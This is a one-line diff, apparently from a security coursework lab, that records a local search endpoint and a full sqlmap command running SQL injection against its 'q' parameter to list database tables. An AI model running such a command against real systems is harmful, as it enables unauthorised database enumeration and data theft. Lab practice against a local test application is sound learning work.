@@ -1,0 +1,1 @@
+http://localhost:3000/rest/products/search?q=apple (GET)  # /home/arpit/sqlmap/sqlmap.py -u http://localhost:3000/rest/products/search?q=apple -p q --dbms=SQLite --batch --level=3 --risk=3 --tables --output-dir=/home/arpit/cns/exp4/sqlmap
